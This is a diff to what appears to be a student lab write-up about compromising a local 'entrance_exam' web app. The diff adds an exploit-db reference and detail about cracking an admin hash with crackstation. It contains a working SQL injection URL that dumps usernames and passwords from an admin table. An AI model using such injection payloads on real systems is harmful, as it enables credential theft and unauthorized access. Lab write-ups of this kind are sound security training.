@@ -14,12 +14,13 @@
 ![image](https://github.com/user-attachments/assets/0678cc22-b65c-4536-a898-f523bb8f8666)
 
 ### How you achieved a foothold
-* Doing research and using searchsploit, I was able to find out about this exploit. To get a foothold, I used this command: `http://127.0.0.1/entrance_exam/take_exam.php?id=%27+UNION+SELECT+1,username||%27;%27||password,3,4,5,6,7+FROM+admin_list;`
+* Doing research and using searchsploit, I was able to find out about this exploit from this website: https://www.exploit-db.com/exploits/50398
+* To get a foothold, I used this command: `http://127.0.0.1/entrance_exam/take_exam.php?id=%27+UNION+SELECT+1,username||%27;%27||password,3,4,5,6,7+FROM+admin_list;`
 
 ![image](https://github.com/user-attachments/assets/a996f483-e367-4b8e-b4a8-0dc96bc43625)
 
 ###  How you achieved root/Administrative level compromise
-* With the screenshot above, I took that hash value, and used crackstation
+* With the screenshot above, I took that hash value, copy pasted it into crackstation. As I thought it'd be more efficient and less troublesome than using hashcat or JTR. 
 
 ![image](https://github.com/user-attachments/assets/653db5db-294b-4da7-8a72-83aebe69e894)
 
